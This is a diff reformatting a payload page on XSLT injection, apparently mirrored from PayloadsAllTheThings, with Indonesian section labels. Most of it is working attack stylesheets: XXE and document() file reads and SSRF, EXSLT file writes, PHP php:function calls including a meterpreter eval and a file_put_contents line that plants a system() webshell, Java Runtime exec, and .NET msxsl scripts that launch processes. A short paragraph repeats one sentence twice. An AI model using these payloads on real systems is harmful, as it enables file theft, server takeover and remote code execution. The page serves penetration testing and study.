@@ -1,28 +1,32 @@
 # XSLT Injection
 
-Source page: https://hexbrainai.com/payloads/XSLT%20Injection
+---
 
-## Overview
+> Kategori: **Injection & Parsing** · Total Bab: **9** · Sumber: https://hexbrainai.com/payloads/XSLT%20Injection
+
+---
+
+## 1. Overview
 
 > Processing an un-validated XSL stylesheet can allow an attacker to change the structure and contents of the resultant XML, include arbitrary files from the file system, or execute arbitrary code
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSLT%20Injection/README.md#xslt-injection
 
-## Tools
+---
+
+## 2. Tools
 
 No known tools currently exist to assist with XSLT exploitation.
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSLT%20Injection/README.md#tools
 
-## Methodology > Determine the Vendor and Version
+---
 
-html / xml
-6 lines
-Copy
+## 3. Methodology > Determine the Vendor and Version
 
-```
+```html
 <?xml version="1.0" encoding="utf-8"?>
 <xsl:stylesheet version="1.0" xmlns:xsl="http://www.w3.org/1999/XSL/Transform">
   <xsl:template match="/fruits">
@@ -31,11 +35,7 @@ Copy
 </xsl:stylesheet>
 ```
 
-html / xml
-8 lines
-Copy
-
-```
+```html
 <?xml version="1.0" encoding="UTF-8"?>
 <html xsl:version="1.0" xmlns:xsl="http://www.w3.org/1999/XSL/Transform" xmlns:php="http://php.net/xsl">
 <body>
@@ -46,18 +46,16 @@ Copy
 </html>
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSLT%20Injection/README.md#determine-the-vendor-and-version
 
-## Methodology > External Entity
+---
+
+## 4. Methodology > External Entity
 
 Don't forget to test for XXE when you encounter XSLT files.
 
-html / xml
-12 lines
-Copy
-
-```
+```html
 <?xml version="1.0" encoding="utf-8"?>
 <!DOCTYPE dtd_sample[<!ENTITY ext_file SYSTEM "C:\secretfruit.txt">]>
 <xsl:stylesheet version="1.0" xmlns:xsl="http://www.w3.org/1999/XSL/Transform">
@@ -72,16 +70,14 @@ Copy
 </xsl:stylesheet>
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSLT%20Injection/README.md#external-entity
 
-## Methodology > Read Files and SSRF Using Document
+---
 
-html / xml
-14 lines
-Copy
+## 5. Methodology > Read Files and SSRF Using Document
 
-```
+```html
 <?xml version="1.0" encoding="utf-8"?>
 <xsl:stylesheet version="1.0" xmlns:xsl="http://www.w3.org/1999/XSL/Transform">
   <xsl:template match="/fruits">
@@ -98,18 +94,16 @@ Copy
 </xsl:stylesheet>
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSLT%20Injection/README.md#read-files-and-ssrf-using-document
 
-## Methodology > Write Files with EXSLT Extension
+---
+
+## 6. Methodology > Write Files with EXSLT Extension
 
 EXSLT, or Extensible Stylesheet Language Transformations, is a set of extensions to the XSLT (Extensible Stylesheet Language Transformations) language. EXSLT, or Extensible Stylesheet Language Transformations, is a set of extensions to the XSLT (Extensible Stylesheet Language Transformations) language.
 
-html / xml
-12 lines
-Copy
-
-```
+```html
 <?xml version="1.0" encoding="UTF-8"?>
 <xsl:stylesheet
   xmlns:xsl="http://www.w3.org/1999/XSL/Transform"
@@ -124,20 +118,16 @@ Copy
 </xsl:stylesheet>
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSLT%20Injection/README.md#write-files-with-exslt-extension
 
-## Methodology > Remote Code Execution with PHP Wrapper
+---
 
-Execute the function
-readfile
-.
+## 7. Methodology > Remote Code Execution with PHP Wrapper
 
-html / xml
-6 lines
-Copy
+Execute the function `readfile`.
 
-```
+```html
 <?xml version="1.0" encoding="UTF-8"?>
 <html xsl:version="1.0" xmlns:xsl="http://www.w3.org/1999/XSL/Transform" xmlns:php="http://php.net/xsl">
 <body>
@@ -146,15 +136,9 @@ Copy
 </html>
 ```
 
-Execute the function
-scandir
-.
+Execute the function `scandir`.
 
-html / xml
-5 lines
-Copy
-
-```
+```html
 <xsl:stylesheet xmlns:xsl="http://www.w3.org/1999/XSL/Transform" xmlns:php="http://php.net/xsl" version="1.0">
   <xsl:template match="/">
     <xsl:value-of name="assert" select="php:function('scandir', '.')"/>
@@ -162,14 +146,9 @@ Copy
 </xsl:stylesheet>
 ```
 
-Execute a remote php file using
-assert
+Execute a remote php file using `assert`
 
-html / xml
-9 lines
-Copy
-
-```
+```html
 <?xml version="1.0" encoding="UTF-8"?>
 <html xsl:version="1.0" xmlns:xsl="http://www.w3.org/1999/XSL/Transform" xmlns:php="http://php.net/xsl">
 <body style="font-family:Arial;font-size:12pt;background-color:#EEEEEE">
@@ -183,11 +162,7 @@ Copy
 
 Execute a PHP meterpreter using PHP wrapper.
 
-html / xml
-8 lines
-Copy
-
-```
+```html
 <xsl:stylesheet xmlns:xsl="http://www.w3.org/1999/XSL/Transform" xmlns:php="http://php.net/xsl" version="1.0">
   <xsl:template match="/">
     <xsl:variable name="eval">
@@ -198,14 +173,9 @@ Copy
 </xsl:stylesheet>
 ```
 
-Execute a remote php file using
-file_put_contents
+Execute a remote php file using `file_put_contents`
 
-html / xml
-5 lines
-Copy
-
-```
+```html
 <xsl:stylesheet xmlns:xsl="http://www.w3.org/1999/XSL/Transform" xmlns:php="http://php.net/xsl" version="1.0">
   <xsl:template match="/">
     <xsl:value-of select="php:function('file_put_contents','/var/www/webshell.php','&lt;?php echo system($_GET[&quot;command&quot;]); ?&gt;')" />
@@ -213,16 +183,14 @@ Copy
 </xsl:stylesheet>
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSLT%20Injection/README.md#remote-code-execution-with-php-wrapper
 
-## Methodology > Remote Code Execution with Java
+---
 
-html / xml
-8 lines
-Copy
+## 8. Methodology > Remote Code Execution with Java
 
-```
+```html
   <xsl:stylesheet version="1.0" xmlns:xsl="http://www.w3.org/1999/XSL/Transform" xmlns:rt="http://xml.apache.org/xalan/java/java.lang.Runtime" xmlns:ob="http://xml.apache.org/xalan/java/java.lang.Object">
     <xsl:template match="/">
       <xsl:variable name="rtobject" select="rt:getRuntime()"/>
@@ -233,11 +201,7 @@ Copy
   </xsl:stylesheet>
 ```
 
-html / xml
-6 lines
-Copy
-
-```
+```html
 <xml version="1.0"?>
 <xsl:stylesheet version="2.0" xmlns:xsl="http://www.w3.org/1999/XSL/Transform" xmlns:java="http://saxon.sf.net/java-type">
 <xsl:template match="/">
@@ -246,16 +210,14 @@ Copy
 </xsl:stylesheet>
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSLT%20Injection/README.md#remote-code-execution-with-java
 
-## Methodology > Remote Code Execution with Native .NET
+---
 
-html / xml
-22 lines
-Copy
+## 9. Methodology > Remote Code Execution with Native .NET
 
-```
+```html
 <xsl:stylesheet version="1.0" xmlns:xsl="http://www.w3.org/1999/XSL/Transform" xmlns:msxsl="urn:schemas-microsoft-com:xslt" xmlns:App="http://www.tempuri.org/App">
     <msxsl:script implements-prefix="App" language="C#">
       <![CDATA[
@@ -280,11 +242,7 @@ Copy
 </xsl:stylesheet>
 ```
 
-html / xml
-26 lines
-Copy
-
-```
+```html
 <?xml version="1.0" encoding="UTF-8"?>
 <xsl:stylesheet version="1.0" xmlns:xsl="http://www.w3.org/1999/XSL/Transform"
 xmlns:msxsl="urn:schemas-microsoft-com:xslt"
@@ -313,5 +271,5 @@ return proc.StandardOutput.ReadToEnd();
 </xsl:stylesheet>
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSLT%20Injection/README.md#remote-code-execution-with-native-net
